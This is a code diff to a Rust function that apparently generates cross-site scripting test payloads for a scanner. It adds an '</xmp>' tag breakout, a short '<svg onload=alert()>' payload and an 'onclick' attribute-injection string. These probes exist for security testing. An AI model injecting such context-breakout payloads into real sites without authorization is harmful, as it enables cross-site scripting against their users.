@@ -609,7 +609,7 @@ pub(crate) fn constrained_payloads(
     if case_folded || profile.no_call() {
         // One payload for every element whose content is text to the parser: an
         // end tag without its start tag is ignored.
-        const CLOSERS: &str = "</title></textarea></stYle></noscript></scRipt>";
+        const CLOSERS: &str = "</title></textarea></stYle></noscript></xmp></scRipt>";
         let svg = format!("<svg onload={REFERENCE_CALL} class={{CLASS}}>");
         match context {
             Ctx::Html(Some(DelimiterType::Comment)) => out.push(format!("-->{svg}")),
@@ -643,7 +643,9 @@ pub(crate) fn constrained_payloads(
         match context {
             Ctx::Html(Some(DelimiterType::Comment)) => out.push(format!("-->{SVG}")),
             Ctx::Html(_) => {
-                out.extend(["", "</title>", "</textarea>"].map(|closer| format!("{closer}{SVG}")))
+                out.extend(["", "</title>", "</textarea>"].map(|closer| format!("{closer}{SVG}")));
+                // One less, for a limit of 20.
+                out.push("<svg onload=alert()>".to_string());
             }
             Ctx::Css(_) => out.push(format!("</stYle>{SVG}")),
             // The cut also hides whether another copy of the value is easier.
@@ -655,6 +657,7 @@ pub(crate) fn constrained_payloads(
                 let handler = |name: &str| format!("x{quote} {name}={quote}alert(1)");
                 out.extend([
                     format!("{quote}>{SVG}"),
+                    handler("onclick"),
                     handler("onerror"),
                     handler("onmouseover"),
                 ]);
